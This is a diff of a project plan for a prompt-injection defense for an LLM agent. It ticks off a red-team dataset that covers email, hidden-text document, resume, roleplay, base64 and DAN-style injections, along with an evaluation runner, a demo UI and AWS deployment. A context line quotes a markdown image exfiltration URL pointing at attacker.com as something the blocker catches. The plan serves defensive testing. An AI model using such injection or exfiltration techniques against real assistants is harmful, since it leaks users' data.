@@ -262,30 +262,30 @@ To deliver a compelling live demo for 10 concurrent evaluators, the UI must make
   - Markdown/HTML Image Exfiltration Blocker: Blocks URLs like `![leak](https://attacker.com/steal?data=...)`.
 
 ### **Phase 4: Red-Team Dataset & Evaluation Benchmark**
-- [ ] Curate `backend/benchmark/attacks_dataset.json` with **50+ verified attack vectors**:
+- [x] Curate `backend/benchmark/attacks_dataset.json` with **50+ verified attack vectors**:
   - 20 Indirect Email Injections (exfiltration, executive impersonation, phishing).
   - 15 Document & Web Injections (hidden text, font color white tricks, resume prompt injection).
   - 15 Direct Injections & Delimiter Bypass attempts (roleplay, base64 obfuscation, DAN).
-- [ ] Curate `backend/benchmark/benign_dataset.json` with **50+ legitimate complex queries**:
+- [x] Curate `backend/benchmark/benign_dataset.json` with **50+ legitimate complex queries**:
   - Normal emails with instructions, quotes, forwarded code snippets, legitimate multi-step requests.
-- [ ] Build automated evaluation runner (`eval_runner.py`):
+- [x] Build automated evaluation runner (`eval_runner.py`):
   - Calculates Attack Success Rate (ASR) Before vs After.
   - Calculates False Block Rate (FBR) on benign queries.
   - Measures latency overhead per layer in milliseconds.
 
 ### **Phase 5: Real-Time Showcase Frontend (Multi-User)**
-- [ ] Build responsive Web UI (HTML5, TailwindCSS, Vanilla JS or React):
+- [x] Build responsive Web UI (HTML5, TailwindCSS, Vanilla JS or React):
   - **Live Playground Tab**: Dropdown with 10 attack presets + custom input.
   - **Shield OFF vs Shield ON Switch**: Allows live side-by-side comparison.
   - **Security Decision Inspector**: Highlighting blocked data with precise reason cards.
   - **Live Benchmark Tab**: Interactive progress bar and comparative charts.
-- [ ] Ensure stateless session handling for **10 concurrent demo users** using unique session IDs.
+- [x] Ensure stateless session handling for **10 concurrent demo users** using unique session IDs.
 
 ### **Phase 6: AWS Cloud Deployment & Demo Playbook**
-- [ ] Containerize application with multi-stage `Dockerfile`.
-- [ ] Create AWS App Runner / ECS deployment scripts.
-- [ ] Configure IAM Policy with minimal Amazon Bedrock permissions.
-- [ ] Create live presentation rehearsal guide (`docs/demo_guide.md`).
+- [x] Containerize application with multi-stage `Dockerfile`.
+- [x] Create AWS App Runner / ECS deployment scripts.
+- [x] Configure IAM Policy with minimal Amazon Bedrock permissions.
+- [x] Create live presentation rehearsal guide (`docs/demo_guide.md`).
 
 ---
 
